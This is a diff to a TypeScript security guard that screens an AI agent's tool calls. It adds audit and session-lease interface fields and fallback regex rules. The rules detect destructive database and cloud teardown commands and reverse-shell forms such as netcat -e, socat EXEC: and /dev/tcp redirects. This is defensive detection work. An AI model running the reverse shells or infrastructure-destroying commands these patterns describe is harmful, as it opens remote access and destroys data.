@@ -157,6 +157,9 @@ export interface ToolGuardVerdictLike {
   signals: string[];
   /** Present only when a reviewed contract drifted. Never a verdict input. */
   contractDrift?: ContractDriftLike;
+  /** read-secret-file (Option B): the core's read-origin credential marker.
+   *  Absent on an older dist and on every non-read verdict. */
+  readOrigin?: true;
   /** Rule → matched-span evidence behind `signals` (issue #192).
    *  #184: optional source/line/chain when the match came from folded script. */
   matches?: Array<{
@@ -178,6 +181,17 @@ export interface ToolGuardVerdictLike {
   /** #1025 — audit-only native-exec provenance observation. Never a verdict
    *  input: attached by the evaluator after the decision is final. */
   nativeExec?: NativeExecLike;
+  /** #1259 — set by the guard when the exec persistence gate RAISED a verdict
+   *  from an `allow`: the PRE-LIFT decision, severity, rule names and spans.
+   *  Audit shape only (see `persistenceAuditProjection`). */
+  persistenceLift?: PersistenceLiftOriginLike;
+}
+/** #1259 — structurally typed like the guard's `PersistenceLiftOrigin`. */
+export interface PersistenceLiftOriginLike {
+  decision: string;
+  severity: string;
+  signals?: readonly string[];
+  matches?: ToolGuardVerdictLike['matches'];
 }
 /** #1025 — structurally typed like ToolGuardVerdictLike; the real type is
  *  `NativeExecObservation` in tool-action-guard.ts. */
@@ -348,8 +362,33 @@ export interface ToolCallContext {
   /** The gateway session this call belongs to (#233). Used to look up a
    *  conversation-level taint; absent means no escalation, never a default. */
   sessionId?: string;
+  /** #854: the host's session KEY (ctx.sessionKey), distinct from the
+   *  ephemeral sessionId. The lease plane reads the host's own session store
+   *  by it to prove a cross-plane pairing; absent means unproven, never a
+   *  default. */
+  sessionKey?: string;
   /** #648: the OpenClaw agent making the call, for the card's WHO line. */
   agentId?: string;
+}
+
+/** #227: what the session-lease gate returns for a scoped call. */
+export interface ActionLeaseGateResult {
+  scope: string;
+  decision: { verdict: string; reason: string };
+  acquired?: boolean;
+  /** Tamper evidence: the ledger hash changed. When two changes were seen
+   *  (#854: both gates of a cross-plane re-entry): `viaHash`, the hash in
+   *  between, when the second change started exactly where the first ended;
+   *  otherwise `later`, the second observation as seen (not joined). */
+  ledgerChanged?: { fromHash: string; viaHash?: string; toHash: string; later?: { fromHash: string; toHash: string } };
+  /** #854: on a `held` verdict, the hold that refused the call — the
+   *  generation (pid instance, namespaces, write token) a cross-plane proof
+   *  must re-confirm before re-entering it. Never echoed in a message. */
+  held?: {
+    holder: string; pid: number | null; pidNs?: string; timeNs?: string; pidStart?: number; token?: string; acquiredAtMs?: number;
+  };
+  /** #854: set only by a strict cross-plane re-entry that confirmed the proven hold unchanged. */
+  crossPlaneReentered?: true;
 }
 
 /**
@@ -769,7 +808,7 @@ const FALLBACK_CATASTROPHIC_PATTERNS: RegExp[] = [
 // `isGatedNpxBunx` (shape-based, #96), not by a DANGEROUS pattern, and a blunt
 // fallback matching them would over-gate `npx tsc`; `uvx`/`dlx` (unconditional)
 // ARE covered. Mirrored in scripts/pre-tool-hook.mjs + hermes/sc_client.py.
-const FALLBACK_DANGEROUS_PATTERNS: Array<{ re: RegExp; signal: string; lockPath?: true; dataQuotes?: true; postureTail?: true }> = [
+const FALLBACK_DANGEROUS_PATTERNS: Array<{ re: RegExp; signal: string; lockPath?: true; dataQuotes?: true; postureTail?: true; inertComments?: true }> = [
   { re: /\brm\b|\bunlink\b|\brmdir\b|(?:(?:^|[;&|(\n]|\$\()\s*(?:\w+=\S*\s+)*(?:sudo\s+)?|\bxargs\s+(?:-{1,2}\S+\s+)*|-exec\s+)shred\b/i, signal: 'file-delete' },
   { re: /\bsudo\b|\bdoas\b|\bsu\s/i, signal: 'privilege-escalation' },
   { re: /\bgit\b[^|\n]*\bpush\b[^|\n]*(--force\b|-f\b|\+)/i, signal: 'git-force-push' },
@@ -785,9 +824,12 @@ const FALLBACK_DANGEROUS_PATTERNS: Array<{ re: RegExp; signal: string; lockPath?
   // #503: database / cloud / infrastructure teardown. Every one of these scored `allow` (benign) — the destruction tiers were filesystem-centric. Command position only, so prose and grep for these words stay quiet; an opening quote counts as a command start so `bash -c` / `ssh host '…'` wrappers are still seen. `dataQuotes`: a match inside a quoted argument of a data command (`grep "…"`, `echo '…'`, `git commit -m "…"`) is a mention, as in the real guard — see fallbackDataQuoteRanges. SQL verbs only behind a database client; DELETE gated only with no WHERE.
   // #503 ReDoS: A verb's second gap stops at the next copy of that verb (`(?!\sdelete\b)`), so a verb-dense line with no separator is linear, not quadratic; the matches and spans are unchanged, because the greedy gap already picked the last verb before the target. That rule holds only when the verb ends on the binary's own line, so two spellings keep the plain gap: a verb reached through its own newline (the `(?<=\n)` arm), and a newline INSIDE the two-word `s3 rm` (the `(?=[^\S\n]*\n)` arm; the stopping arm takes same-line `[^\S\n]+` only). Each runs at most once per start, so the row stays linear.
   { re: /(?:^|[;&|(\n"'`]|\$\()\s*(?:\w+=\S*\s+)*(?:sudo\s+)?(?:(?:env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|exec)\b(?:\s+(?:-{1,2}\S+|\w+=\S*|\d+[smhd]?))*\s+)*(?:sudo\s+)?(?:[\w.~-]*\/)*(?:(?:psql|mysql|mariadb|sqlite3|sqlcmd|duckdb|clickhouse(?:-client)?|cockroach)\b[^\n]*\b(?:drop\s+(?:database|schema|table)\b|truncate\s+(?:table\s+)?(?!-)[\w."`[\]]|delete\s+from\s+[\w."`[\]]+\s*(?:;|["']|$))|dropdb\b|mysqladmin\b[^|;&\n]*\sdrop\b|mongo(?:sh)?\b[^\n]*(?:dropDatabase|\.drop)\s*\(|redis-cli\b[^|;&\n]*\bflush(?:all|db)\b|(?:terraform|tofu|terragrunt)\b[^|;&\n]*\s(?:destroy\b|(?<=\n)apply\b[^|;&\n]*\s-destroy\b|apply\b(?:(?!\sapply\b)[^|;&\n])*\s-destroy\b)|pulumi\b[^|;&\n]*\s(?:destroy|down)\b|kubectl\b[^|;&\n]*\s(?:(?<=\n)delete\b[^|;&\n]*|delete\b(?:(?!\sdelete\b)[^|;&\n])*)\s(?:ns|namespaces?|pvc?|persistentvolumes?|persistentvolumeclaims?|deploy(?:ments?)?|statefulsets?|sts|nodes?|crds?|customresourcedefinitions?|all)\b(?![-.])|kubectl\b[^|;&\n]*\s(?:(?<=\n)delete\b[^|;&\n]*|delete\b(?:(?!\sdelete\b)[^|;&\n])*)\s--all\b|helm\b[^|;&\n]*\s(?:uninstall|delete)\b|aws\b[^|;&\n]*\s(?:terminate-instances|delete-[\w-]+|rb|(?<=\n)s3\s+rm\b[^|;&\n]*\s--recursive|s3(?=[^\S\n]*\n)\s+rm\b[^|;&\n]*\s--recursive|s3[^\S\n]+rm\b(?:(?!\ss3\s+rm\b)[^|;&\n])*\s--recursive)\b|gcloud\b[^|;&\n]*\sdelete\b|gsutil\b[^|;&\n]*\s(?:rb\b|(?<=\n)rm\b[^|;&\n]*\s-\w*r|rm\b(?:(?!\srm\b)[^|;&\n])*\s-\w*r)|az\b[^|;&\n]*\s(?:group|vm)\s+delete\b|doctl\b[^|;&\n]*\s(?:delete|rm)\b|gh\s+(?:repo\s+delete\b|api\b[^|;&\n]*(?:-X|--method)[\s=]*DELETE\b)|docker(?:-compose)?\b[^|;&\n]*\s(?:system\s+prune|volume\s+(?:prune|rm)|(?<=\n)down\b[^|;&\n]*\s(?:-v|--volumes)\b|down\b(?:(?!\sdown\b)[^|;&\n])*\s(?:-v|--volumes)\b)|(?:flyctl|fly)\s+(?:apps?\s+(?:destroy|delete)|destroy|volumes?\s+(?:destroy|delete)|postgres\s+(?:destroy|delete))\b|heroku\s+(?:apps:destroy|pg:reset)\b|vercel\s+(?:rm|remove)\b|wrangler\s+delete\b)/i, signal: 'destroy-data-or-infra', dataQuotes: true },
+  // #1005: reverse shell — netcat exec flags or netcat piped into a shell, socat EXEC:/SYSTEM:/SHELL: with a network address, a shell whose stdin is a /dev/tcp|udp socket, `exec N<>/dev/tcp` then a shell on that descriptor, an interactive shell piped into netcat. Mirrors the guard row byte for byte (see its comment for the arms, command position and why it stays linear). `dataQuotes`: a hit inside a data quote (`echo "…"`, `grep "…"`) is a mention. `inertComments`: the row runs on the text with its shell comments blanked, as the guard strips them (`# docs: 'nc -e'` runs nothing).
+  { re: /(?:^|(?<![^\\]\\)(?:[;|("'`]|(?<![<>])&(?!>)|(?<![^\\]\\\r)\n))[^\S\n]*(?:(?:(?:if|then|elif|else|while|until|do|!|\{)|\w+=(?:[^\s;&|"'`(\\<>]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n])*|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?:[^\s;&|"'`(\\<>]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n])+)(?:[^\S\n]|(?<!\\)\\\r?\n)+)*(?:(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[ABEFGHIJKLMNOPQSVWXYZbdefijklmnoqsvwxyz]*[acughpCUrtTDR](?=[^\S\n]|\\\r?\n)|-(?:auth-type|login-class|user|group|host|prompt|close-from|other-user|role|type|command-timeout|chdir|chroot)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![ABEFGHIJKLMNOPQSVWXYZbdefijklmnoqsvwxyz]*[acughpCUrtTDR](?=[^\S\n]|\\\r?\n)|-(?:auth-type|login-class|user|group|host|prompt|close-from|other-user|role|type|command-timeout|chdir|chroot)(?=[^\S\n]|\\\r?\n)))|\w+=|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|doas(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[ABDEFGHIJKLMNOPQRSTUVWXYZbcdefghijklmnopqrstvwxyz]*[auC](?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![ABDEFGHIJKLMNOPQRSTUVWXYZbcdefghijklmnopqrstvwxyz]*[auC](?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|env(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[ABDEFGHIJKLMNOQRTUVWXYZbcdefghijklmnopqrstvwxyz]*[auCSP](?=[^\S\n]|\\\r?\n)|-(?:argv0|unset|chdir|split-string)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![ABDEFGHIJKLMNOQRTUVWXYZbcdefghijklmnopqrstvwxyz]*[auCSP](?=[^\S\n]|\\\r?\n)|-(?:argv0|unset|chdir|split-string)(?=[^\S\n]|\\\r?\n)))|\w+=|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|timeout(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:\d+(?:\.\d*)?|\.\d+)[smhd]?(?=[^\S\n]|\\\r?\n)|(?:-(?:(?:[A-Zabcdefghijlmnopqrtuvwxyz]*[sk](?=[^\S\n]|\\\r?\n)|-(?:signal|kill-after)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![A-Zabcdefghijlmnopqrtuvwxyz]*[sk](?=[^\S\n]|\\\r?\n)|-(?:signal|kill-after)(?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|time(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[A-Zabcdeghijklmnpqrstuvwxyz]*[fo](?=[^\S\n]|\\\r?\n)|-(?:format|output)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![A-Zabcdeghijklmnpqrstuvwxyz]*[fo](?=[^\S\n]|\\\r?\n)|-(?:format|output)(?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|stdbuf(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[A-Zabcdfghjklmnpqrstuvwxyz]*[ioe](?=[^\S\n]|\\\r?\n)|-(?:input|output|error)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![A-Zabcdfghjklmnpqrstuvwxyz]*[ioe](?=[^\S\n]|\\\r?\n)|-(?:input|output|error)(?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|nice(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[A-Zabcdefghijklmopqrstuvwxyz]*[n](?=[^\S\n]|\\\r?\n)|-(?:adjustment)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![A-Zabcdefghijklmopqrstuvwxyz]*[n](?=[^\S\n]|\\\r?\n)|-(?:adjustment)(?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|ionice(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[ABCDEFGHIJKLMNOQRSTUVWXYZabdefghijklmoqrstvwxyz]*[cnpPu](?=[^\S\n]|\\\r?\n)|-(?:class|classdata|pid|pgid|uid)(?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![ABCDEFGHIJKLMNOQRSTUVWXYZabdefghijklmoqrstvwxyz]*[cnpPu](?=[^\S\n]|\\\r?\n)|-(?:class|classdata|pid|pgid|uid)(?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|exec(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-(?:(?:[A-Zbcdefghijklmnopqrstuvwxyz]*[a](?=[^\S\n]|\\\r?\n))(?:[^\S\n]|(?<!\\)\\\r?\n)+(?![\s#]|\\\r?\n)|(?![A-Zbcdefghijklmnopqrstuvwxyz]*[a](?=[^\S\n]|\\\r?\n)))|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*|(?:nohup|setsid|command|builtin|busybox)(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?:(?:-|(?:\d+|&(?=>))?(?:<>|>>|[<>]&?)[^\S\n]*(?![<>&\s]))(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))*))*)(?:[^\S\n]|(?<!\\)\\\r?\n)+)*(?:(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!["']?(?:-[A-Za-z]*[ec]|--(?:sh-|lua-)?exec(?![\w-])))(?!#)(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+["']?(?:-[A-Za-z]*[ec]|--(?:sh-|lua-)?exec(?![\w-]))|[^\S\n]*\|(?!\|)[^\S\n]*(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S])))|(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?socat'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?socat"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?socat)(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?=(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!["']?(?:[eE][xX][eE][cC]|[sS][yY][sS][tT][eE][mM]|[sS][hH][eE][lL][lL]):)(?!#)(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*(?:[^\S\n]|(?<!\\)\\\r?\n)+["']?(?:[eE][xX][eE][cC]|[sS][yY][sS][tT][eE][mM]|[sS][hH][eE][lL][lL]):)(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!["']?(?:[tT][cC][pP]|[uU][dD][pP]|[sS][cC][tT][pP]|[oO][pP][eE][nN][sS][sS][lL]|[sS][sS][lL]|[sS][oO][cC][kK][sS]|[pP][rR][oO][xX][yY]|[vV][sS][oO][cC][kK])[\w-]*:)(?!#)(?:[^\s;&|"'`(\\]|(?!["'(][^\S\n]*(?:(?:if|then|elif|else|while|until|do|!|\{)(?:[^\S\n]|(?<!\\)\\\r?\n)|\w+=|(?:\d+|&(?=>))?[<>]|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:sudo|doas|env|nohup|timeout|time|stdbuf|nice|ionice|setsid|command|builtin|exec|busybox)(?:[^\S\n]|(?<!\\)\\\r?\n)|["']?(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)|socat)(?![\w.-])))["'(]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*(?:[^\S\n]|(?<!\\)\\\r?\n)+["']?(?:[tT][cC][pP]|[uU][dD][pP]|[sS][cC][tT][pP]|[oO][pP][eE][nN][sS][sS][lL]|[sS][sS][lL]|[sS][oO][cC][kK][sS]|[pP][rR][oO][xX][yY]|[vV][sS][oO][cC][kK])[\w-]*:|(?:'(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)'|"(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash)"|(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:bash|sh|zsh|dash|ksh|ash))(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))(?:(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!-[A-Za-z]*i[A-Za-z]*(?![^\s;&|]))(?!#)(?:[^\s;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*(?:[^\S\n]|(?<!\\)\\\r?\n)+-[A-Za-z]*i[A-Za-z]*(?![^\s;&|])(?:(?:[^\S\n]|(?<!\\)\\\r?\n)+(?!#)(?:[^\s;&|"'`()\\]|(?<!\\)\\[^\r\n]|(?<=[<>])&|(?<![<>])&(?=>))+)*[^\S\n]*\|(?!\|)[^\S\n]*(?:(?:\.{1,2}|~[\w-]*)?\/(?:[\w.~-]*\/)*)?(?:nc(?:\.(?:traditional|openbsd))?|netcat|ncat)(?=[\s;&|)<>]|\\\r?\n|(?![\s\S]))|(?:(?!(?<![^\\]\\)(?<![\d<>&])0?<>?[^\S\n]*(?:"\/dev\/(?:tcp|udp)\/[^"\s]*"|'\/dev\/(?:tcp|udp)\/[^'\s]*'|\/de